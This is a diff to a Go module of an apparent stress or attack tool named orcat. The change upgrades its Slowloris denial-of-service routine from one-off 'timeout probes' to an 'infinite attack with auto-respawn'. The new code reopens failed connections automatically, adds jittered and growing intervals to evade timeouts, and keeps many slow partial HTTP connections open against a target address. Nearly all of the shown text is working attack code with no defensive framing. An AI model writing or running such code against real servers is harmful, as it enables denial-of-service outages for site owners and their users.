@@ -5,9 +5,14 @@ import (
 	"context"
 	"crypto/tls"
 	"fmt"
+	"math"
+	"math/rand"
 	"net"
+	"os"
+	"os/signal"
 	"sync"
 	"sync/atomic"
+	"syscall"
 	"time"
 
 	"github.com/qxbao/orcat/utils"
@@ -21,7 +26,9 @@ type SlowlorisAttack struct {
 }
 
 func New(config *utils.Config) *SlowlorisAttack {
-	logger, _ := zap.NewDevelopment()
+	opt := zap.NewDevelopmentConfig()
+	opt.DisableCaller = true
+	logger, _ := opt.Build()
 
 	return &SlowlorisAttack{
 		Attack: models.Attack{
@@ -54,11 +61,32 @@ type probeResult struct {
 	startTime time.Time
 }
 
+func calculateInterval(baseInterval time.Duration, chunkCount int) time.Duration {
+	growthFactor := 1.0 + 0.1*math.Sqrt(float64(chunkCount))
+	if growthFactor > 2.0 {
+		growthFactor = 2.0
+	}
+
+	adjustedInterval := time.Duration(float64(baseInterval) * growthFactor)
+	jitterPercent := 0.3
+	jitterRange := float64(adjustedInterval) * jitterPercent
+	jitter := (rand.Float64()*2 - 1) * jitterRange
+
+	finalInterval := time.Duration(float64(adjustedInterval) + jitter)
+
+	minInterval := baseInterval / 2
+	if finalInterval < minInterval {
+		finalInterval = minInterval
+	}
+
+	return finalInterval
+}
+
 func (s *SlowlorisAttack) Start() error {
 	addr := s.Config.GetAddr()
 	nThread := *s.Config.Nthread
 
-	s.logger.Info("Starting Slowloris timeout probes",
+	s.logger.Info("Starting Slowloris infinite attack with auto-respawn",
 		zap.String("addr", addr),
 		zap.Int("threads", nThread),
 		zap.Duration("interval", *s.Config.Interval),
@@ -71,9 +99,12 @@ func (s *SlowlorisAttack) Start() error {
 	ctx, cancel := context.WithCancel(context.Background())
 	defer cancel()
 
+	sigChan := make(chan os.Signal, 1)
+	signal.Notify(sigChan, os.Interrupt, syscall.SIGTERM)
+
 	results := make([]probeResult, nThread)
 	var mu sync.Mutex
-	var wg sync.WaitGroup
+	respawnChan := make(chan int, nThread*10)
 
 	go func() {
 		tick := time.NewTicker(1 * time.Second)
@@ -101,37 +132,70 @@ func (s *SlowlorisAttack) Start() error {
 		}
 	}
 
-	for i := 0; i < nThread; i++ {
-		id := i + 1
-		wg.Add(1)
-		go func(id int, res *probeResult) {
-			defer wg.Done()
-			s.runProbe(ctx, id, res, &mu)
-		}(id, &results[i])
-		time.Sleep(100 * time.Millisecond)
+	go func() {
+		for {
+			select {
+			case <-ctx.Done():
+				return
+			case idx := <-respawnChan:
+				time.Sleep(500 * time.Millisecond)
+				go s.runProbeWithRespawn(ctx, idx+1, &results[idx], &mu, respawnChan, idx)
+			}
+		}
+	}()
+
+	for i, result := range results {
+		go s.runProbeWithRespawn(ctx, i+1, &result, &mu, respawnChan, i)
 	}
 
 	ticker := time.NewTicker(300 * time.Millisecond)
 	defer ticker.Stop()
-
-	go func() {
-		wg.Wait()
-		cancel()
-	}()
+	printer := &utils.Printer{}
 
 	for {
 		select {
-		case <-ctx.Done():
+		case <-sigChan:
+			fmt.Println()
+			s.logger.Info("Received interrupt signal, shutting down gracefully...")
+			cancel()
+			time.Sleep(500 * time.Millisecond)
 			mu.Lock()
-			printTable(results)
+			printTable(results, printer)
 			mu.Unlock()
 			fmt.Println()
-			s.logger.Info("All probes completed")
+			s.logger.Info("Shutdown complete")
 			return nil
 		case <-ticker.C:
 			mu.Lock()
-			printTable(results)
+			printTable(results, printer)
 			mu.Unlock()
+		}
+	}
+}
+
+func (s *SlowlorisAttack) runProbeWithRespawn(ctx context.Context, id int, res *probeResult, mu *sync.Mutex, respawnChan chan int, idx int) {
+	s.runProbe(ctx, id, res, mu)
+	select {
+	case <-ctx.Done():
+		return
+	default:
+		mu.Lock()
+		finalState := res.state
+		mu.Unlock()
+
+		if finalState == stateError || finalState == stateClosed {
+			select {
+			case respawnChan <- idx:
+			case <-ctx.Done():
+				return
+			}
+		}
+		if finalState == stateTimeout {
+			select {
+			case respawnChan <- idx:
+			case <-ctx.Done():
+				return
+			}
 		}
 	}
 }
@@ -210,10 +274,12 @@ func (s *SlowlorisAttack) runProbe(ctx context.Context, id int, res *probeResult
 		}
 	}()
 
-	tick := time.NewTicker(*s.Config.Interval)
-	defer tick.Stop()
-
 	for {
+		mu.Lock()
+		currentChunks := res.chunks
+		mu.Unlock()
+		interval := calculateInterval(*s.Config.Interval, currentChunks)
+
 		select {
 		case <-ctx.Done():
 			mu.Lock()
@@ -221,7 +287,7 @@ func (s *SlowlorisAttack) runProbe(ctx context.Context, id int, res *probeResult
 			res.duration = time.Since(start)
 			mu.Unlock()
 			return
-		case <-tick.C:
+		case <-time.After(interval):
 			if atomic.LoadInt32(&closed) == 1 {
 				mu.Lock()
 				res.state = stateClosed
@@ -229,7 +295,9 @@ func (s *SlowlorisAttack) runProbe(ctx context.Context, id int, res *probeResult
 				mu.Unlock()
 				return
 			}
+			mu.Lock()
 			line := fmt.Sprintf("X-Probe-%d: %d\r\n", id, res.chunks)
+			mu.Unlock()
 			if _, err := conn.Write([]byte(line)); err != nil {
 				mu.Lock()
 				res.state = stateError
@@ -252,11 +320,21 @@ func (s *SlowlorisAttack) runProbe(ctx context.Context, id int, res *probeResult
 	}
 }
 
-func printTable(results []probeResult) {
-	fmt.Print("\033[H\033[2J")
-	fmt.Printf("%-5s %-10s %-10s %-8s %s\n", "ID", "STATE", "DURATION", "CHUNKS", "ERR")
-	for _, r := range results {
-		fmt.Printf("%-5d %-10s %-10v %-8d %s\n",
-			r.id, r.state, r.duration.Truncate(100*time.Millisecond), r.chunks, r.err)
-	}
+func printTable(results []probeResult, printer *utils.Printer) {
+	printer.PrintTable(
+		[]string{"Thread ID", "State", "Duration", "Chunks Sent", "Error"},
+		func() [][]string {
+			rows := make([][]string, len(results))
+			for i, r := range results {
+				rows[i] = []string{
+					fmt.Sprintf("%d", r.id),
+					string(r.state),
+					r.duration.String(),
+					fmt.Sprintf("%d", r.chunks),
+					r.err,
+				}
+			}
+			return rows
+		}(),
+	)
 }
